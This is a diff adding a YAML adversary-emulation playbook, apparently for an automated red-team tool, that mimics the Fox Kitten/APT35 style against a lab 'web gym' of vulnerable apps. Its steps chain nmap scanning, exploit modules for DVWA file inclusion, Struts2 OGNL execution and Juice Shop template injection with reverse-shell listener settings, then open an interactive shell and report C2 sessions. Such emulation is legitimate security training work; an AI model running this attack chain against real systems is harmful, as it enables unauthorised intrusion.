@@ -1,0 +1,71 @@
+name: apt_web_kitten
+version: 2
+description: 'Charming Kitten (Fox Kitten, APT35, alias Pioneer Kitten) emulation
+  across the web gym: appliance-grade web exploitation, DVWA file-inclusion
+  recon and authenticated edge-service probing in the Fox Kitten style.'
+enabled: true
+tags:
+- apt
+- kitten
+- apt35
+- web
+- gym
+platforms:
+- linux
+defaults:
+  lhost: 127.0.0.1
+  lport: '4444'
+steps:
+- id: scope
+  phase: recon
+  description: Bind the gym target.
+  run: assign target {target}
+- id: scan
+  phase: recon
+  description: Scan once and reuse the XML on later runs.
+  run: lazynmap {target}
+  skip_if_exists: sessions/scan_{target}.nmap.xml
+  timeout: 900
+- id: dvwa_lfi
+  phase: initial_access
+  description: DVWA local file inclusion foothold (T1083 over T1190).
+  run: python3 modules/atomic_exploit_bridge.py run --id web_dvwa_lfi --rhost {target}
+    --lhost {lhost} --lport {lport} --port 8080 --feed
+  timeout: 180
+  continue_on_error: true
+- id: struts_ognl
+  phase: initial_access
+  description: Struts2 Jakarta OGNL code execution (T1190).
+  run: python3 modules/atomic_exploit_bridge.py run --id web_struts_ognl --rhost
+    {target} --lhost {lhost} --lport {lport} --port 9090 --feed
+  timeout: 180
+  continue_on_error: true
+- id: juice_ssti
+  phase: initial_access
+  description: Template-injection probe deconfliction on Juice Shop.
+  run: python3 modules/atomic_exploit_bridge.py run --id web_juice_ssti --rhost
+    {target} --lhost {lhost} --lport {lport} --port 3000 --feed
+  timeout: 180
+  continue_on_error: true
+- id: sweep
+  phase: execution
+  description: Full YAML exploit sweep from scan triggers.
+  run: atomic_exploit
+  timeout: 600
+  continue_on_error: true
+- id: shell
+  phase: postexp
+  description: Open the interactive shell through the exec-capable foothold.
+  run: atomic_shell --interactive {target}
+  timeout: 120
+  continue_on_error: true
+- id: sync
+  phase: report
+  description: Mirror the loop graphs into world model and objectives.
+  run: lazy_sync
+  continue_on_error: true
+- id: session
+  phase: report
+  description: Refresh the C2 session report.
+  run: create_session_json
+  continue_on_error: true
